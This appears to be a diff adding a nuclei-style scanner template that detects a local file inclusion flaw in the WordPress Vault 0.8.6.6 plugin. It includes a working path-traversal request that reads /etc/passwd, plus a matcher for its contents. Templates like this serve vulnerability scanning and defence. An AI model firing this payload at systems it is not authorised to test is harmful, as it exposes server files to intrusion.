@@ -1,0 +1,32 @@
+id: wp-vault-local-file-inclusion
+name: WordPress Vault 0.8.6.6 - Local File Inclusion
+author: 0x_Akoko
+severity: high
+description: WordPress Vault 0.8.6.6 is vulnerable to local file inclusion.
+tags:
+- lfi
+- edb
+- wp-plugin
+- wordpress
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/40850
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /?wpv-image=..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
